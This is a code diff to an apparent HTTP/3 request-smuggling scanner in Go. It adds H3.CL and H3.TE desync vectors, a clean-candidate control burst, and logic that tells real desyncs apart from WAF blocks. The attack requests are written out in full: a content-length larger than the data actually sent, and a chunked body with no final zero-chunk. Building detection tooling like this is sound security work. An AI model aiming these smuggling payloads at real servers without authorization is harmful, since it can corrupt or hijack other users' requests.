@@ -4,21 +4,25 @@ import (
 	"context"
 	"errors"
 	"fmt"
-	"net"
 	"time"
 
 	quic "github.com/bogdanfinn/quic-go-utls"
 )
 
-// H3CLProbe targets the classic H3.CL translation desync: a front-end forwards
-// a Content-Length larger than the DATA frame to a keep-alive HTTP/1.1 origin,
-// then forwards the next request (the victim) on the same upstream socket. The
-// origin consumes the victim's request line as the tail of the candidate body,
-// so the victim is truncated or answered with 400/404 instead of its baseline.
+// H3CLProbe targets the H3.CL / H3.TE translation desync: a front-end forwards
+// a framing header that disagrees with the DATA frame to a keep-alive HTTP/1.1
+// origin, then forwards the next request (the victim) on the same upstream
+// socket. The origin consumes the victim's request line as the tail of the
+// candidate body, so the victim is truncated or answered with 400/404.
 //
-// The canary is intentionally not the detector here. The detector is the
-// victim's own response deviating from a baseline victim measured on the same
-// connection, with a clean-candidate control to reject an unstable target.
+// Detection is intentionally not "the body changed". A safe origin may render
+// a nonce/timestamp on every response, and a WAF may ban the whole batch with
+// 403/429. The probe therefore:
+//   - compares normalized skeletons, never raw body strings;
+//   - runs the same parallel victim burst in the control and the attack;
+//   - requires a heterogeneous shift inside the burst (some victims stay at
+//     baseline while others shift), and treats a uniform block/abort as
+//     target_rejected with no finding.
 type H3CLProbe struct {
 	Path           string
 	Timeout        time.Duration
@@ -29,6 +33,14 @@ type H3CLProbe struct {
 	// victim lands on the same TCP socket as the candidate; the burst raises
 	// the chance that at least one does.
 	VictimBurst int
+	// Vectors overrides the default H3.CL POST, H3.CL GET and H3.TE POST cases.
+	Vectors []h3CLVector
+}
+
+type h3CLVector struct {
+	Name   string
+	Attack H3Request
+	Clean  H3Request
 }
 
 func (p *H3CLProbe) Name() string { return "h3-cl" }
@@ -45,17 +57,9 @@ func (p *H3CLProbe) ExecutePacket(ctx context.Context, target Target, dialer H3P
 	if dialer == nil {
 		return nil, errors.New("probe: h3-cl probe needs a packet dialer")
 	}
-	addr, err := net.ResolveUDPAddr("udp", target.Addr)
-	if err != nil {
-		return nil, fmt.Errorf("probe: h3-cl target address: %w", err)
-	}
 	timeout := p.Timeout
 	if timeout <= 0 {
 		timeout = h3DefaultTimeout
-	}
-	declared := p.DeclaredLength
-	if declared <= 0 {
-		declared = 64
 	}
 	path := p.Path
 	if path == "" {
@@ -67,17 +71,6 @@ func (p *H3CLProbe) ExecutePacket(ctx context.Context, target Target, dialer H3P
 	started := time.Now()
 	defer func() { res.Duration = time.Since(started) }()
 
-	pc, err := dialer.ListenPacket(ctx, "udp", target.Addr)
-	if err != nil {
-		return nil, err
-	}
-	defer pc.Close()
-	tr, err := DialH3(ctx, pc, addr, authority, p.Insecure)
-	if err != nil {
-		return res, fmt.Errorf("probe: h3-cl baseline unavailable: %w", err)
-	}
-	defer tr.Close()
-
 	victimReq := H3Request{
 		Method:    "GET",
 		Authority: authority,
@@ -88,147 +81,297 @@ func (p *H3CLProbe) ExecutePacket(ctx context.Context, target Target, dialer H3P
 			{Name: "x-omni-h3-victim", Value: h3CLVictimNonce},
 		},
 	}
-	baseline, err := tr.Do(ctx, victimReq, timeout)
-	if err != nil || baseline.Status == 0 {
-		return res, fmt.Errorf("probe: h3-cl baseline unavailable: %w", err)
-	}
-	res.Responses = append(res.Responses, h3ResponseRecord(1, baseline))
-
-	// Control: a clean candidate must leave the victim identical to baseline.
-	cleanCandidate := H3Request{
-		Method:    "GET",
-		Authority: authority,
-		Path:      path,
-		Headers:   []H3Header{{Name: "user-agent", Value: "omnislash-probe/1"}},
-	}
-	if _, err := tr.Do(ctx, cleanCandidate, timeout); err != nil {
-		res.Findings = append(res.Findings, Finding{
-			Kind: "h3_control_unstable", Confidence: ConfidenceLow,
-			Detail: fmt.Sprintf("clean candidate failed: %v", err),
-		})
-		return res, nil
-	}
-	controlVictim, err := tr.Do(ctx, victimReq, timeout)
-	if err != nil || !sameH3Response(baseline, controlVictim) {
-		res.Findings = append(res.Findings, Finding{
-			Kind: "h3_control_unstable", Confidence: ConfidenceLow,
-			Detail: fmt.Sprintf("clean candidate changed the victim (err=%v); refusing to claim a desync", err),
-		})
-		return res, nil
-	}
-
-	// Attack: CL larger than the DATA frame. Keep the candidate stream open so
-	// the translator forwards a partial body and waits for the rest.
-	candidate := H3Request{
-		Method:    "GET",
-		Authority: authority,
-		Path:      path,
-		Headers: []H3Header{
-			{Name: "user-agent", Value: "omnislash-probe/1"},
-			{Name: "content-length", Value: fmt.Sprintf("%d", declared)},
-		},
-		Body: []byte("short"),
-	}
-	candStream, err := tr.StartRequest(ctx, candidate, timeout, false)
-	if err != nil {
-		return res, fmt.Errorf("probe: h3-cl candidate unavailable: %w", err)
-	}
-	// Give the translator a moment to forward the candidate headers and the
-	// short DATA frame before the victim streams arrive. Reading the candidate
-	// response here would deadlock: the vulnerable upstream is still waiting
-	// for the rest of the declared body.
-	time.Sleep(25 * time.Millisecond)
-
 	burst := p.VictimBurst
 	if burst <= 0 {
 		burst = 4
 	}
-	victimStreams := make([]*quic.Stream, 0, burst)
-	for i := 0; i < burst; i++ {
-		stream, err := tr.StartRequest(ctx, victimReq, timeout, true)
+	vectors := p.Vectors
+	if vectors == nil {
+		vectors = p.defaultVectors(authority, path)
+	}
+
+	for _, vector := range vectors {
+		if err := ctx.Err(); err != nil {
+			return res, err
+		}
+		// Each vector gets a fresh QUIC connection. A desync can corrupt the
+		// upstream stream, and a later control on the same connection would then
+		// look unstable for the wrong reason.
+		pc, err := dialer.ListenPacket(ctx, "udp", target.Addr)
 		if err != nil {
-			break
+			return nil, err
 		}
-		victimStreams = append(victimStreams, stream)
-	}
-	victims := make([]*H3Response, 0, len(victimStreams))
-	victimErrs := make([]error, 0, len(victimStreams))
-	for _, stream := range victimStreams {
-		v, err := tr.ReadResponse(ctx, stream, timeout)
-		victims = append(victims, v)
-		victimErrs = append(victimErrs, err)
-		if v != nil {
-			res.Responses = append(res.Responses, h3ResponseRecord(len(res.Responses)+1, v))
+		addr, err := h3PinnedPacketAddr(pc)
+		if err != nil {
+			_ = pc.Close()
+			return res, fmt.Errorf("probe: h3-cl pinned address: %w", err)
 		}
-	}
-	// The vulnerable upstream now answers the candidate after consuming the
-	// victim prefix; the response may be a 200 with the glued body or a 400.
-	candResp, candErr := tr.ReadResponse(ctx, candStream, timeout)
-	_ = candStream.Close()
-	if candResp != nil {
-		res.Responses = append(res.Responses, h3ResponseRecord(len(res.Responses)+1, candResp))
-	}
-
-	res.Payloads = append(res.Payloads,
-		fmt.Sprintf("baseline_victim status=%d body=%q", baseline.Status, string(baseline.Body)),
-		fmt.Sprintf("attack_candidate declared_cl=%d data_bytes=%d status=%d error=%v", declared, len(candidate.Body), statusOf(candResp), candErr),
-	)
-	for i, v := range victims {
-		res.Payloads = append(res.Payloads,
-			fmt.Sprintf("attack_victim[%d] status=%d body=%q error=%v", i, statusOf(v), h3BodyString(v), victimErrs[i]))
-	}
-
-	// Confirmed desync: at least one valid victim no longer looks like its
-	// baseline. A connection error alone is not enough (the front-end may have
-	// torn the whole connection down); require an actual response.
-	for i, victim := range victims {
-		if victim != nil && (victim.Status != baseline.Status || string(victim.Body) != string(baseline.Body)) {
+		tr, err := DialH3(ctx, pc, addr, authority, p.Insecure)
+		if err != nil {
+			_ = pc.Close()
 			res.Findings = append(res.Findings, Finding{
-				Kind: "h3_cl_desync", Confidence: ConfidenceHigh, Score: 1,
-				Detail: fmt.Sprintf("victim[%d] changed after a CL=%d/DATA=%d candidate: status %d->%d, body %q->%q",
-					i, declared, len(candidate.Body), baseline.Status, victim.Status, string(baseline.Body), string(victim.Body)),
+				Kind: "h3_baseline_unavailable", Confidence: ConfidenceLow,
+				Detail: fmt.Sprintf("%s baseline connection failed: %v", vector.Name, err),
 			})
-			res.Mutation = "h3-cl"
-			res.RawPair = &RawPair{
-				Clean:    renderH3ForDump(cleanCandidate),
-				Mutated:  renderH3ForDump(candidate),
-				Mutation: "h3-cl",
+			continue
+		}
+
+		baseline, err := tr.Do(ctx, victimReq, timeout)
+		if err != nil || baseline == nil || baseline.Status == 0 {
+			_ = tr.Close()
+			_ = pc.Close()
+			res.Findings = append(res.Findings, Finding{
+				Kind: "h3_baseline_unavailable", Confidence: ConfidenceLow,
+				Detail: fmt.Sprintf("%s baseline victim failed: %v", vector.Name, err),
+			})
+			continue
+		}
+		baselineNorm := normalizeH3Response(baseline)
+		res.Responses = append(res.Responses, h3ResponseRecord(len(res.Responses)+1, baseline))
+
+		// Control: same burst as the attack, but a clean candidate whose
+		// framing matches its DATA. If this is unstable, no finding is valid.
+		if _, err := tr.Do(ctx, vector.Clean, timeout); err != nil {
+			_ = tr.Close()
+			_ = pc.Close()
+			res.Findings = append(res.Findings, Finding{
+				Kind: "h3_control_unstable", Confidence: ConfidenceLow,
+				Detail: fmt.Sprintf("%s clean candidate failed: %v", vector.Name, err),
+			})
+			continue
+		}
+		controlVictims, controlErrs := p.burst(ctx, tr, victimReq, burst, timeout)
+		if len(controlVictims) != burst || anyH3Error(controlErrs) || !h3BurstMatches(controlVictims, baselineNorm, baseline.Status) {
+			_ = tr.Close()
+			_ = pc.Close()
+			res.Findings = append(res.Findings, Finding{
+				Kind: "h3_control_unstable", Confidence: ConfidenceLow,
+				Detail: fmt.Sprintf("%s clean burst was not stable; refusing to claim a desync", vector.Name),
+			})
+			continue
+		}
+
+		// Attack: keep the candidate stream open so a vulnerable translator
+		// forwards a partial framing unit and waits for the rest.
+		candStream, err := tr.StartRequest(ctx, vector.Attack, timeout, false)
+		if err != nil {
+			_ = tr.Close()
+			_ = pc.Close()
+			res.Findings = append(res.Findings, Finding{
+				Kind: "h3_candidate_unavailable", Confidence: ConfidenceLow,
+				Detail: fmt.Sprintf("%s candidate stream failed: %v", vector.Name, err),
+			})
+			continue
+		}
+		time.Sleep(25 * time.Millisecond)
+		victims, victimErrs := p.burst(ctx, tr, victimReq, burst, timeout)
+		candResp, candErr := tr.ReadResponse(ctx, candStream, timeout)
+		_ = candStream.Close()
+
+		if candResp != nil {
+			res.Responses = append(res.Responses, h3ResponseRecord(len(res.Responses)+1, candResp))
+		}
+		for _, v := range victims {
+			if v != nil {
+				res.Responses = append(res.Responses, h3ResponseRecord(len(res.Responses)+1, v))
 			}
+		}
+		_ = tr.Close()
+		_ = pc.Close()
+
+		outcome := classifyH3Burst(baseline, baselineNorm, victims, victimErrs, candResp, candErr)
+		res.Payloads = append(res.Payloads, fmt.Sprintf(
+			"%s candidate_status=%d candidate_error=%v stable=%d shifted=%d blocked=%d lost=%d other=%d outcome=%s",
+			vector.Name, statusOf(candResp), candErr, outcome.stable, outcome.shifted, outcome.blocked, outcome.lost, outcome.other, outcome.kind))
+		if outcome.stop {
 			return res, nil
 		}
-	}
-	for i, victim := range victims {
-		if victim != nil && (h3BodyOrHeadersContain(candResp, h3CLVictimNonce) || h3BodyOrHeadersContain(candResp, string(baseline.Body))) {
+		switch outcome.kind {
+		case "desync":
+			kind := "h3_cl_desync"
+			if vector.Name == "h3-te-post" {
+				kind = "h3_te_desync"
+			}
 			res.Findings = append(res.Findings, Finding{
-				Kind: "h3_cl_response_shift", Confidence: ConfidenceHigh, Score: 1,
-				Detail: fmt.Sprintf("candidate response carried victim[%d] body/nonce; upstream responses were shifted", i),
+				Kind: kind, Confidence: ConfidenceHigh, Score: 1,
+				Detail: outcome.detail,
 			})
-			res.Mutation = "h3-cl"
-			return res, nil
-		}
-	}
-	for i, err := range victimErrs {
-		if err != nil && victims[i] == nil {
+			res.Mutation = vector.Name
+			if res.RawPair == nil {
+				res.RawPair = &RawPair{
+					Clean:    renderH3ForDump(vector.Clean),
+					Mutated:  renderH3ForDump(vector.Attack),
+					Mutation: vector.Name,
+				}
+			}
+		case "victim_lost":
 			res.Findings = append(res.Findings, Finding{
 				Kind: "h3_cl_victim_lost", Confidence: ConfidenceMedium,
-				Detail: fmt.Sprintf("victim[%d] produced no response after the candidate: %v", i, err),
+				Detail: outcome.detail,
 			})
-			break
 		}
 	}
 	return res, nil
 }
 
-func sameH3Response(a, b *H3Response) bool {
-	if a == nil || b == nil {
-		return a == b
+func (p *H3CLProbe) burst(ctx context.Context, tr *H3Transport, victimReq H3Request, n int, timeout time.Duration) ([]*H3Response, []error) {
+	streams := make([]*quic.Stream, 0, n)
+	for i := 0; i < n; i++ {
+		stream, err := tr.StartRequest(ctx, victimReq, timeout, true)
+		if err != nil {
+			break
+		}
+		streams = append(streams, stream)
 	}
-	return a.Status == b.Status && string(a.Body) == string(b.Body)
+	victims := make([]*H3Response, 0, len(streams))
+	errs := make([]error, 0, len(streams))
+	for _, stream := range streams {
+		resp, err := tr.ReadResponse(ctx, stream, timeout)
+		victims = append(victims, resp)
+		errs = append(errs, err)
+	}
+	return victims, errs
 }
 
-func h3BodyString(r *H3Response) string {
-	if r == nil {
-		return ""
+func (p *H3CLProbe) defaultVectors(authority, path string) []h3CLVector {
+	declared := p.DeclaredLength
+	if declared < 8 {
+		declared = 64
 	}
-	return string(r.Body)
+	short := []byte("short")
+	cl := func(n int64) []H3Header {
+		return []H3Header{
+			{Name: "user-agent", Value: "omnislash-probe/1"},
+			{Name: "content-length", Value: fmt.Sprintf("%d", n)},
+		}
+	}
+	return []h3CLVector{
+		{
+			Name: "h3-cl-post",
+			Attack: H3Request{
+				Method: "POST", Authority: authority, Path: path,
+				Headers: cl(declared), Body: short,
+			},
+			Clean: H3Request{
+				Method: "POST", Authority: authority, Path: path,
+				Headers: cl(int64(len(short))), Body: short,
+			},
+		},
+		{
+			Name: "h3-cl-get",
+			Attack: H3Request{
+				Method: "GET", Authority: authority, Path: path,
+				Headers: cl(declared), Body: short,
+			},
+			Clean: H3Request{
+				Method: "GET", Authority: authority, Path: path,
+				Headers: cl(int64(len(short))), Body: short,
+			},
+		},
+		{
+			Name: "h3-te-post",
+			Attack: H3Request{
+				Method: "POST", Authority: authority, Path: path,
+				Headers: []H3Header{
+					{Name: "user-agent", Value: "omnislash-probe/1"},
+					{Name: "transfer-encoding", Value: "chunked"},
+				},
+				// 5-byte chunk, no terminating 0-chunk: the origin waits for
+				// the next chunk and consumes the victim framing as data.
+				Body: []byte("5\r\nshort\r\n"),
+			},
+			Clean: H3Request{
+				Method: "POST", Authority: authority, Path: path,
+				Headers: []H3Header{
+					{Name: "user-agent", Value: "omnislash-probe/1"},
+					{Name: "transfer-encoding", Value: "chunked"},
+				},
+				Body: []byte("5\r\nshort\r\n0\r\n\r\n"),
+			},
+		},
+	}
+}
+
+type h3BurstOutcome struct {
+	kind                                  string // "", "desync", "victim_lost"
+	stable, shifted, blocked, lost, other int
+	detail                                string
+	stop                                  bool
+}
+
+func classifyH3Burst(baseline *H3Response, baselineNorm string, victims []*H3Response, errs []error, cand *H3Response, candErr error) h3BurstOutcome {
+	out := h3BurstOutcome{}
+	total := len(victims)
+	for i, victim := range victims {
+		if victim == nil || (i < len(errs) && errs[i] != nil) {
+			out.lost++
+			continue
+		}
+		if h3IsWAFStatus(victim.Status) {
+			out.blocked++
+			continue
+		}
+		if victim.Status == baseline.Status && normalizeH3Response(victim) == baselineNorm {
+			out.stable++
+			continue
+		}
+		if h3IsShiftStatus(victim.Status) || victim.Status == baseline.Status {
+			out.shifted++
+			continue
+		}
+		out.other++
+	}
+	candBlocked := cand != nil && h3IsWAFStatus(cand.Status)
+	allFailed := total > 0 && out.blocked+out.lost+out.other == total
+	uniformShift := total > 0 && out.stable == 0 && out.shifted == total
+	responseShift := cand != nil && h3BodyOrHeadersContain(cand, h3CLVictimNonce)
+
+	// Uniform block/abort is a WAF or a front-end rejection, not a desync.
+	// Stop the vector loop: a global ban would poison every later control.
+	if candBlocked || allFailed || (uniformShift && !responseShift) {
+		out.kind = ""
+		out.detail = "uniform block/abort"
+		out.stop = true
+		return out
+	}
+	if candErr != nil && cand == nil && out.stable > 0 && out.lost > 0 && out.shifted == 0 {
+		out.kind = "victim_lost"
+		out.detail = fmt.Sprintf("candidate produced no response and %d/%d victims were lost", out.lost, total)
+		return out
+	}
+	if responseShift && out.stable > 0 {
+		out.kind = "desync"
+		out.detail = "candidate response carried the victim body/nonce while other victims stayed at baseline"
+		return out
+	}
+	// High confidence requires heterogeneity: some victims stayed at the
+	// baseline and at least one shifted to 400/404/405/truncated.
+	if out.stable > 0 && out.shifted > 0 {
+		out.kind = "desync"
+		out.detail = fmt.Sprintf("heterogeneous victim shift: %d stable, %d shifted, %d blocked, %d lost, %d other", out.stable, out.shifted, out.blocked, out.lost, out.other)
+		return out
+	}
+	if out.stable > 0 && out.lost > 0 && out.shifted == 0 {
+		out.kind = "victim_lost"
+		out.detail = fmt.Sprintf("heterogeneous victim loss: %d stable, %d lost", out.stable, out.lost)
+	}
+	return out
+}
+
+func h3BurstMatches(victims []*H3Response, baselineNorm string, baselineStatus int) bool {
+	for _, victim := range victims {
+		if victim == nil || victim.Status != baselineStatus || normalizeH3Response(victim) != baselineNorm {
+			return false
+		}
+	}
+	return true
+}
+
+func anyH3Error(errs []error) bool {
+	for _, err := range errs {
+		if err != nil {
+			return true
+		}
+	}
+	return false
 }
